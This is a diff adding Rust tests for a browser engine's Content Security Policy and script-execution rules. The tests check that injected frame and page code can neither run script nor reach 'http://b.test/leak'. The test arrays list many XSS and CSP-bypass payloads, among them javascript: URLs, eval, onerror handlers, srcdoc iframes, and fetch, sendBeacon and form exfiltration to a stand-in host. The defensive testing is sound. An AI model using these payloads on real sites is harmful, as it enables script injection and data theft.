@@ -274,3 +274,102 @@ fn a_document_that_permits_nothing_sends_nothing() {
         assert_eq!(requests(&h), Vec::<String>::new(), "{code}");
     }
 }
+
+#[test]
+fn a_frame_without_a_policy_does_not_lend_its_freedom_to_the_page() {
+    let policy = "default-src 'none'; script-src 'nonce-n'; frame-src http://a.test/free; form-action 'none'";
+    for code in [
+        "const s = d.createElement('script'); s.src = 'http://b.test/leak'; d.body.append(s)",
+        "const s = document.createElement('script'); s.src = 'http://b.test/leak'; d.body.append(s)",
+        "const s = document.createElement('script'); s.textContent = 'globalThis.ran = 1'; d.body.append(s)",
+        "const s = d.createElement('script'); s.type = 'module'; s.src = 'http://b.test/leak'; d.body.append(s)",
+        "const s = d.createElement('script'); s.type = 'module'; s.textContent = 'import \"http://b.test/leak\"; globalThis.ran = 1'; d.body.append(s)",
+        "d.body.innerHTML = '<img src=http://b.test/leak onerror=\"globalThis.ran = 1\">'",
+        "const i = new p.Image(); i.src = 'http://b.test/leak'",
+        "const i = d.createElement('img'); i.src = 'http://b.test/leak'; d.body.append(i)",
+        "const l = d.createElement('link'); l.rel = 'stylesheet'; l.href = 'http://b.test/leak'; d.head.append(l)",
+        "const s = d.createElement('style'); s.textContent = 'body { background: url(http://b.test/leak) }'; d.head.append(s)",
+        "d.body.style.background = 'url(http://b.test/leak)'",
+        "d.body.setAttribute('style', 'background: url(http://b.test/leak)')",
+        "const f = d.createElement('iframe'); f.src = 'http://b.test/leak'; d.body.append(f)",
+        "const f = d.createElement('iframe'); f.srcdoc = '<script>top.ran = 1<\\/script>'; d.body.append(f)",
+        "const f = d.createElement('iframe'); d.body.append(f); f.contentDocument.write('<script>top.ran = 1<\\/script><img src=http://b.test/leak>')",
+        "p.eval('globalThis.ran = 1')",
+        "p.Function('globalThis.ran = 1')()",
+        "p.setTimeout('globalThis.ran = 1')",
+        "d.body.setAttribute('onclick', 'globalThis.ran = 1'); d.body.click()",
+        "d.write('<script>globalThis.ran = 1<\\/script>')",
+        "d.open(); d.write('<script>globalThis.ran = 1<\\/script><img src=http://b.test/leak>'); d.close()",
+        "p.location.href = 'javascript:globalThis.ran = 1'",
+        "const a = d.createElement('a'); a.href = 'javascript:globalThis.ran = 1'; d.body.append(a); a.click()",
+        "const a = document.createElement('a'); a.href = 'javascript:globalThis.ran = 1'; a.target = '_top'; document.body.append(a); a.click()",
+        "open('javascript:globalThis.ran = 1', '_top')",
+        "p.fetch('http://b.test/leak').catch(() => {})",
+        "const x = new p.XMLHttpRequest(); x.open('GET', 'http://b.test/leak'); x.send()",
+        "p.navigator.sendBeacon('http://b.test/leak', 'x')",
+        "new p.EventSource('http://b.test/leak')",
+        "new p.Worker('http://a.test/leak')",
+        "new p.FontFace('x', 'url(http://b.test/leak)').load().catch(() => {})",
+        "const f = d.createElement('form'); f.action = 'http://b.test/leak'; d.body.append(f); f.submit()",
+        "const f = document.createElement('form'); f.action = 'http://b.test/leak'; d.body.append(f); f.submit()",
+    ] {
+        let mut h = page(policy, "<iframe src=/free></iframe>", &[(&format!("{A}/free"), doc(""))]);
+        assert_eq!(requests(&h), ["http://a.test/free"]);
+        let _ = h.page.eval_in_frame(0, &format!("(() => {{ const p = parent, d = p.document; {code} }})()"));
+        settle(&mut h);
+        assert_eq!(h.page.url(), "http://a.test/", "{code}");
+        assert_eq!(ran(&mut h), "null", "{code}");
+        assert!(!requests(&h).iter().any(|u| u.contains("leak")), "{code}: {:?}", requests(&h));
+    }
+}
+
+#[test]
+fn strict_dynamic_permits_no_script_of_the_parser() {
+    let policy = "script-src 'nonce-n' 'strict-dynamic' http://b.test 'unsafe-inline'";
+    let files = [("http://b.test/x.js", js("globalThis.ran = 1"))];
+    for code in [
+        "document.write('<script src=http://b.test/x.js><\\/script>')",
+        "document.write('<script>globalThis.ran = 1<\\/script>')",
+        "document.body.innerHTML = '<script src=http://b.test/x.js><\\/script>'",
+        "document.body.innerHTML = '<iframe srcdoc=\"<script src=http://b.test/x.js></script><script>top.ran = 1</script>\"></iframe>'",
+        "document.body.innerHTML = '<b onclick=\"globalThis.ran = 1\">'; document.querySelector('b').click()",
+        "location.href = 'javascript:globalThis.ran = 1'",
+        "eval('globalThis.ran = 1')",
+        "const t = document.createElement('template'); t.innerHTML = '<script src=http://b.test/x.js><\\/script>'; document.body.append(t.content)",
+        "const d = new DOMParser().parseFromString('<script src=http://b.test/x.js><\\/script>', 'text/html'); document.body.append(d.querySelector('script'))",
+        "document.body.append(document.importNode(new DOMParser().parseFromString('<script src=http://b.test/x.js><\\/script>', 'text/html').querySelector('script'), true))",
+    ] {
+        let mut h = page(policy, &format!("<p>x</p><script nonce=n>try {{ {code} }} catch {{}}</script>"), &files);
+        assert_eq!(ran(&mut h), "null", "{code}");
+    }
+}
+
+#[test]
+fn a_script_that_a_parser_call_made_does_not_run_after_a_copy() {
+    // HTML Standard: `innerHTML` and `DOMParser` make scripts that are "already started", and a copy has the same
+    // state. Without a policy too, HTML text that a page puts into the tree in these ways runs no script element.
+    const S: &str = "<script>globalThis.ran = 1<\\/script>";
+    for code in [
+        "const d = document.createElement('div'); d.innerHTML = 'SCRIPT'; document.body.append(d.cloneNode(true))",
+        "const d = document.createElement('div'); d.innerHTML = 'SCRIPT'; document.body.append(document.importNode(d, true))",
+        "const d = document.createElement('div'); d.innerHTML = 'SCRIPT'; document.body.append(d.firstChild.cloneNode(true))",
+        "const d = document.createElement('div'); d.innerHTML = 'SCRIPT'; const r = document.createRange(); r.selectNodeContents(d); document.body.append(r.cloneContents())",
+        "const t = document.createElement('template'); t.innerHTML = 'SCRIPT'; document.body.append(document.importNode(t.content, true))",
+        "const d = document.createElement('div'); d.innerHTML = '<template>SCRIPT</template>'; document.body.append(d.firstChild.content)",
+        "const d = document.createElement('div'); d.innerHTML = '<template><template>SCRIPT</template></template>'; document.body.append(d.firstChild.content.firstChild.content.cloneNode(true))",
+        "document.body.insertAdjacentHTML('beforeend', '<template>SCRIPT</template>'); document.body.append(document.body.lastChild.cloneNode(true).content)",
+        "document.body.setHTMLUnsafe('<template>SCRIPT</template>'); document.body.append(document.body.lastChild.content)",
+        "const d = new DOMParser().parseFromString('SCRIPT', 'text/html'); document.body.append(document.importNode(d.querySelector('script'), true))",
+        "const d = new DOMParser().parseFromString('<html xmlns=\"http://www.w3.org/1999/xhtml\">SCRIPT</html>', 'application/xhtml+xml'); document.body.append(d.querySelector('script'))",
+        "const d = new DOMParser().parseFromString('<html xmlns=\"http://www.w3.org/1999/xhtml\">SCRIPT</html>', 'text/xml'); document.body.append(document.importNode(d.documentElement, true))",
+        "document.body.append(document.getElementById('old').cloneNode(true))",
+    ] {
+        let mut h = page("", "<script id=old>globalThis.ran = (globalThis.ran ?? 0) + 1</script>", &[]);
+        eval(&mut h, &format!("globalThis.ran = null; {}", code.replace("SCRIPT", S)));
+        assert_eq!(ran(&mut h), "null", "{code}");
+    }
+    // A script that did not run yet runs in its copy.
+    let mut h = page("", "", &[]);
+    eval(&mut h, "const s = document.createElement('script'); s.textContent = 'globalThis.ran = 1'; document.body.append(s.cloneNode(true))");
+    assert_eq!(ran(&mut h), "1");
+}
